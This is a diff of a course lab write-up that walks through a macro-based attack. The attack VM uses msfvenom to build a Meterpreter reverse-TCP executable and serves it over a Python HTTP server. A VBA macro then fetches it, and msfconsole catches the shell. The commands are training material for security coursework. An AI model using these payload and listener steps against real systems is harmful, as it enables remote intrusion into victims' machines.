@@ -13,6 +13,7 @@
 <img width="352" height="190" alt="image" src="https://github.com/user-attachments/assets/dfdb5954-1f82-46b6-bbd1-d9e132a7ba19" />
 
 3. In the VBA editor, delete the default content and paste the provided macro code
+   * [Provided Macro Code](https://github.com/sophialevasseur/SEC-335/blob/main/Week%205/provided_macro_code.txt)
 4. Replace the placeholder IP address (YOUR_ACTUAL_IP) with the IP address of your attack VM
 <img width="530" height="297" alt="image" src="https://github.com/user-attachments/assets/d74feaac-5466-49f6-8d37-56ddabb9a0bc" />
 
@@ -21,9 +22,11 @@
    * `msfvenom -p windows/x64/meterpreter/reverse_tcp LHOST=<KALI_IP> LPORT=6666 -f exe > RAT.exe`
    * `cd ~/Desktop`
    * `python3 -m http.server 8000`
-<img width="611" height="246" alt="image" src="https://github.com/user-attachments/assets/dafa2351-9ad4-4901-9079-8119fcf4e377" />
+<img width="609" height="310" alt="image" src="https://github.com/user-attachments/assets/b5a778a6-3efa-4641-94e9-1c4a1268a315" />
 
 6. Click the Play button in the VBA editor to execute the macro
+<img width="534" height="218" alt="image" src="https://github.com/user-attachments/assets/bd913ab7-ceb2-4d0c-b4bd-a32533cb6405" />
+
 
 7. Verify that a shell session is established in Metasploit
    * `msfconsole -q`
@@ -33,7 +36,7 @@
    * `set LPORT 6666`
    * `exploit -j`
 
-<img width="464" height="210" alt="image" src="https://github.com/user-attachments/assets/ba2f5cca-a6b3-4839-ad26-bb2d12fa6a94" />
+<img width="683" height="504" alt="image" src="https://github.com/user-attachments/assets/b872a044-bc49-46da-abd9-ebd81b4186b3" />
 
 ***
 
@@ -41,9 +44,10 @@
 
 8. Kill the Metasploit session and restart the listener for subsequent tasks
 
-<img width="473" height="92" alt="image" src="https://github.com/user-attachments/assets/a869ba29-dd2d-4c98-8082-b05011fb366b" />
 
 ***
+9. Launcher.exe in the documents folder on windows:
+<img width="510" height="225" alt="image" src="https://github.com/user-attachments/assets/0616c32a-888f-4fb0-a75d-19ce977e0a0f" />
 
 # Submission💯 
 <img width="473" height="185" alt="image" src="https://github.com/user-attachments/assets/eabdc6df-e60b-4ab2-a827-b14b855b0653" />
